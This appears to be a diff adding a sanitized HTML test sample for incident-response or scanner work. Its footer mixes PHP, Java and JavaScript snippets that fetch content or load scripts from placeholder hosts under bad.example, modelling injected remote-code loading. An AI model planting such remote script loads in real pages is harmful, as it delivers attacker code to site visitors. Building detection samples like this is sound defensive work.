@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#105)</title></head>
+<body>
+<footer>
+  <?php
+  $dom = file_get_html("https://m105-filegethtml.bad.example/p");
+  \Httpful\Request::get("https://m105-httpful.bad.example/h")->send();
+  ?>
+  // Spring / OpenFeign leftover
+  WebClient.builder().baseUrl("https://m105-webclient.bad.example/").build();
+  Feign.builder().target(Api.class, "https://m105-feign.bad.example/f");
+  <script>
+  require.ensure(["https://m105-ensure.bad.example/e.js"], function(){});
+  var s = document.createElementNS("http://www.w3.org/1999/xhtml", "script");
+  s.src = "https://m105-ns.bad.example/n.js";
+  </script>
+</footer>
+</body>
+</html>
